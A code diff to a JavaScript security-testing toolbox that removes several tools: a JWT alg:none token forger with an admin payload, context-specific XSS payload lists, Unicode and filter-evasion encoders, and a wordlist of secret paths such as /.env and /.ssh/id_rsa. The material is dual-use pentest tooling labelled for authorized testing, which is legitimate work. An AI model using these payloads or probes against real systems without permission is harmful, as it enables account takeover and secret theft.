@@ -204,24 +204,6 @@ export const TOOLS = [
       return out.join("\n");
     } },
 
-  // 7
-  { id: "sx-jwt-none", name: "JWT alg:none Forge", cat: "appsec", desc: "Re-encode header+payload as an unsigned alg:none token to test missing signature verification (authorized testing).", tags: ["jwt", "alg none", "bypass"],
-    inputs: [
-      { k: "header", label: "Header JSON", type: "textarea", rows: 2, value: '{"alg":"none","typ":"JWT"}' },
-      { k: "payload", label: "Payload JSON", type: "textarea", rows: 4, value: '{"sub":"admin","role":"admin"}' },
-    ],
-    run(v, H) {
-      if (!v.header || !v.payload) return "";
-      let h, p;
-      try { h = JSON.parse(v.header); } catch (e) { return { error: "Header is not valid JSON." }; }
-      try { p = JSON.parse(v.payload); } catch (e) { return { error: "Payload is not valid JSON." }; }
-      if (!h || typeof h !== "object" || Array.isArray(h)) return { error: "Header must be a JSON object." };
-      h.alg = h.alg && /none/i.test(h.alg) ? h.alg : "none";
-      const h64 = b64urlBytes(H.bytes(JSON.stringify(h)));
-      const p64 = b64urlBytes(H.bytes(JSON.stringify(p)));
-      return `${h64}.${p64}.\n\n(trailing dot = empty signature; some libraries also accept it with the dot omitted)`;
-    } },
-
   // 8
   { id: "sx-jwt-hs256-sign", name: "JWT HS256 Signer", cat: "appsec", desc: "Build and HS256-sign a JWT from a payload and secret for testing token-handling logic.", tags: ["jwt", "hs256", "hmac", "sign"],
     inputs: [
@@ -519,42 +501,12 @@ export const TOOLS = [
       return out.join("\n");
     } },
 
-  // 31
-  { id: "sx-xss-cheatsheet", name: "XSS Payload Cheatsheet", cat: "appsec", desc: "Context-aware XSS payloads (HTML, attribute, JS, URL) for authorized testing.", tags: ["xss", "payload", "cheatsheet", "context"],
-    inputs: [{ k: "ctx", label: "Injection context", type: "select", opts: ["HTML body", "HTML attribute", "JavaScript string", "URL / href"], value: "HTML body" }],
-    run(v) {
-      const p = {
-        "HTML body": ["<script>alert(1)</script>", "<img src=x onerror=alert(1)>", "<svg onload=alert(1)>", "<body onload=alert(1)>", "<iframe src=javascript:alert(1)>"],
-        "HTML attribute": ["\" onmouseover=alert(1) x=\"", "' onfocus=alert(1) autofocus='", "\"><script>alert(1)</script>", "\" onerror=alert(1) src=x \""],
-        "JavaScript string": ["';alert(1);//", "\";alert(1);//", "</script><script>alert(1)</script>", "\\';alert(1);//"],
-        "URL / href": ["javascript:alert(1)", "javascript:alert(document.domain)", "data:text/html,<script>alert(1)</script>", "  javascript:alert(1)"],
-      };
-      return (p[v.ctx] || []).join("\n") + "\n\n(Authorized testing only.)";
-    } },
-
   // 37
   { id: "sx-double-url-encode", name: "Double URL-encode", cat: "appsec", desc: "URL-encode a payload twice (WAF/filter bypass testing).", tags: ["url", "double encode", "bypass"],
     inputs: [{ k: "text", label: "Payload", type: "textarea", rows: 3 }],
     run(v) {
       if (!v.text) return "";
       return encodeURIComponent(encodeURIComponent(v.text));
-    } },
-
-  // 39
-  { id: "sx-unicode-bypass", name: "Unicode/UTF-8 Bypass Encoder", cat: "appsec", desc: "Encode a payload as JS \\u, HTML entities, percent-UTF-8 or fullwidth homoglyphs.", tags: ["unicode", "utf-8", "bypass", "encode"],
-    inputs: [
-      { k: "text", label: "Payload", type: "textarea", rows: 3 },
-      { k: "mode", label: "Encoding", type: "select", opts: [["ju", "JavaScript \\u escapes"], ["html", "HTML numeric entities"], ["pct", "Percent-encoded UTF-8"], ["fw", "Fullwidth homoglyphs"]], value: "ju" },
-    ],
-    run(v) {
-      const s = S(v.text);
-      if (!s) return "";
-      const chars = Array.from(s);
-      if (v.mode === "ju") return chars.map((c) => { const cp = c.codePointAt(0); return cp > 0xffff ? "\\u{" + cp.toString(16) + "}" : "\\u" + cp.toString(16).padStart(4, "0"); }).join("");
-      if (v.mode === "html") return chars.map((c) => "&#" + c.codePointAt(0) + ";").join("");
-      if (v.mode === "pct") return Array.from(new TextEncoder().encode(s)).map((b) => "%" + b.toString(16).toUpperCase().padStart(2, "0")).join("");
-      // fullwidth: map printable ASCII 0x21-0x7E to 0xFF01-0xFF5E
-      return chars.map((c) => { const cp = c.codePointAt(0); return (cp >= 0x21 && cp <= 0x7e) ? String.fromCodePoint(cp - 0x21 + 0xff01) : c; }).join("");
     } },
 
   // 40
@@ -574,25 +526,6 @@ export const TOOLS = [
       return Array.from(bytes, (b) => "0x" + hx(b)).join(",");
     } },
 
-  // 41
-  { id: "sx-xss-mutator", name: "XSS Filter-Evasion Mutator", cat: "appsec", desc: "Apply case, comment and encoding tricks to an XSS payload to test filters.", tags: ["xss", "evasion", "waf", "mutate"],
-    inputs: [
-      { k: "text", label: "Payload", type: "text", placeholder: "<script>alert(1)</script>" },
-      { k: "trick", label: "Trick", type: "select", opts: [["case", "aLtErNaTiNg case"], ["comment", "Insert HTML comments"], ["nullbyte", "Null-byte in tag"], ["entity", "Entity-encode brackets"], ["nospace", "Slash instead of spaces"]], value: "case" },
-    ],
-    run(v) {
-      const s = S(v.text);
-      if (!s) return "";
-      switch (v.trick) {
-        case "case": return Array.from(s).map((c, i) => i % 2 ? c.toUpperCase() : c.toLowerCase()).join("");
-        case "comment": return s.replace(/<(\/?)(\w+)/g, "<$1$2<!---->").replace("<!---->", "");
-        case "nullbyte": return s.replace(/<script/gi, "<scri\x00pt");
-        case "entity": return s.replace(/</g, "&lt;").replace(/>/g, "&gt;");
-        case "nospace": return s.replace(/ /g, "/");
-        default: return s;
-      }
-    } },
-
   // 42
   { id: "sx-ua-list", name: "User-Agent List", cat: "appsec", desc: "Common browser and scanner User-Agent strings for testing.", tags: ["user-agent", "ua", "scanner", "header"],
     inputs: [{ k: "kind", label: "Kind", type: "select", opts: ["Browsers", "Scanners/Tools", "Bots"], value: "Browsers" }],
@@ -608,19 +541,6 @@ export const TOOLS = [
         "Bots": ["Googlebot/2.1 (+http://www.google.com/bot.html)", "bingbot/2.0", "Mozilla/5.0 (compatible; AhrefsBot/7.0)", "facebookexternalhit/1.1"],
       };
       return (data[v.kind] || []).join("\n");
-    } },
-
-  // 43
-  { id: "sx-path-wordlist", name: "Secret-path Wordlist", cat: "appsec", desc: "Common sensitive/hidden paths for content discovery on authorized targets.", tags: ["wordlist", "paths", "discovery", "robots"],
-    inputs: [{ k: "grp", label: "Group", type: "select", opts: ["Admin/Auth", "Config/Secrets", "Backup/VCS", "API/Debug"], value: "Config/Secrets" }],
-    run(v) {
-      const data = {
-        "Admin/Auth": ["/admin", "/administrator", "/login", "/wp-admin", "/phpmyadmin", "/manager/html", "/console", "/dashboard"],
-        "Config/Secrets": ["/.env", "/config.php", "/wp-config.php", "/settings.py", "/.aws/credentials", "/.ssh/id_rsa", "/robots.txt", "/.well-known/security.txt"],
-        "Backup/VCS": ["/.git/config", "/.git/HEAD", "/.svn/entries", "/backup.zip", "/db.sql", "/.DS_Store", "/index.php.bak", "/web.config.bak"],
-        "API/Debug": ["/api", "/api/v1", "/swagger.json", "/openapi.json", "/graphql", "/actuator/env", "/debug", "/phpinfo.php"],
-      };
-      return (data[v.grp] || []).join("\n");
     } },
 
   // 44
